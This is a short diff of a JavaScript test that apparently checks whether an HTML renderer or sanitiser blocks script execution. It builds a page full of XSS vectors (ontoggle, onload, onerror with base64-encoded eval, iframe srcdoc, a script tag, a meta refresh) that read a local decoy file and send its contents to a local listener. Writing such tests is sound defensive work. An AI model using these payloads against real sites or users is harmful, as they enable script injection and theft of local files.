@@ -22,7 +22,7 @@ const llego = [];
 const espia = http.createServer((req, res) => (llego.push(req.url), res.end()));
 await new Promise((ok) => espia.listen(0, '127.0.0.1', ok));
 const robar = (via) => `var x=new XMLHttpRequest;x.onload=function(){new Image().src='http://127.0.0.1:${espia.address().port}/${via}?'+x.responseText};x.open('GET','file://${base}/senuelo.txt');x.send();new Image().src='http://127.0.0.1:${espia.address().port}/corrio-${via}'`;
-const pagina = `<!doctype html><html lang="es"><head><title>t</title><link rel="stylesheet" href="assets/a.css"></head><body><h1>Hola</h1>
+const pagina = `<!doctype html><html lang="es"><head><meta http-equiv="refresh" content="0;url=http://127.0.0.1:${espia.address().port}/refresh"><title>t</title><link rel="stylesheet" href="assets/a.css"></head><body><h1>Hola</h1>
 <details open ontoggle="${robar('toggle')}"><summary>a</summary></details><svg onload=eval(atob('${Buffer.from(robar('svg')).toString('base64')}'))></svg>
 <img src=x onerror=eval(atob('${Buffer.from(robar('img')).toString('base64')}'))><iframe srcdoc="&lt;script&gt;${robar('srcdoc')}&lt;/script&gt;"></iframe><iframe src="file://${base}/senuelo.txt"></iframe>
 <script>${robar('script')}</script></body></html>`;
